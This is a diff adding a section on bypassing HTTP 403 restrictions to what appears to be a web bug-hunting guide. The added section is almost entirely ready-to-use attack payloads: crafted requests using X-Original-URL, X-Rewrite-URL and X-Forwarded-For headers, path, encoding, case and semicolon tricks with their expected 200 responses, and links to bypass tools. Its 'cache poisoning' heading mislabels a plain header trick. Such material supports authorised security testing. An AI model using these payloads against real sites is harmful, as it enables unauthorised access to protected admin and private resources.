@@ -406,6 +406,79 @@ Cross-references for the chain:
 
 ---
 
+## 403 / Forbidden Bypass Techniques
+
+When an endpoint returns 403, try these bypass techniques:
+
+### Header-Based Bypasses
+```http
+GET /admin HTTP/1.1
+Host: target.com
+
+# Try with X-Original-URL or X-Rewrite-URL:
+GET /anything HTTP/1.1
+Host: target.com
+X-Original-URL: /admin
+
+# Or:
+X-Rewrite-URL: /admin
+X-Forwarded-For: 127.0.0.1
+```
+
+### Path Manipulation
+```
+# Directory-based:
+site.com/secret       → 403
+site.com/secret/*     → 200
+site.com/secret/./    → 200
+site.com/secret..;/   → 200
+
+# File-based:
+site.com/secret.txt   → 403
+site.com/secret.txt/  → 200
+site.com/%2f/secret.txt/ → 200
+site.com/./secret/..  → 200
+
+# Protocol-based:
+https://site.com/secret → 403
+http://site.com/secret  → 200
+```
+
+### URL Encoding & Case
+```
+# Case variation:
+site.com/admin   → 403
+site.com/aDmIN   → 200
+
+# Appending %2e:
+site.com/admin         → 403
+site.com/%2e/admin     → 200
+
+# Semicolon injection:
+site.com/;/secret    → 200
+site.com/.;/secret   → 200
+site.com//;//secret  → 200
+```
+
+### Web Cache Poisoning Bypass
+```http
+GET /anything HTTP/1.1
+Host: victim.com
+X-Original-URL: /admin
+```
+
+### Tools
+```bash
+# 403bypasser
+https://github.com/yunemse48/403bypasser
+
+# 4-ZERO-3
+https://github.com/Dheerajmadhukar/4-ZERO-3
+
+# bypass-403 (Go)
+https://github.com/daffainfo/bypass-403
+```
+
 ## Function-Level Access Control (Broken Authorization)
 
 Authentication bypass gets you *in*; **function-level access control** failures let an already-authenticated low-privilege user reach privileged *functions* the UI never offered them. This is the authorization sibling of `hunt-idor` (object-level access) — test both whenever you hold any authenticated session.
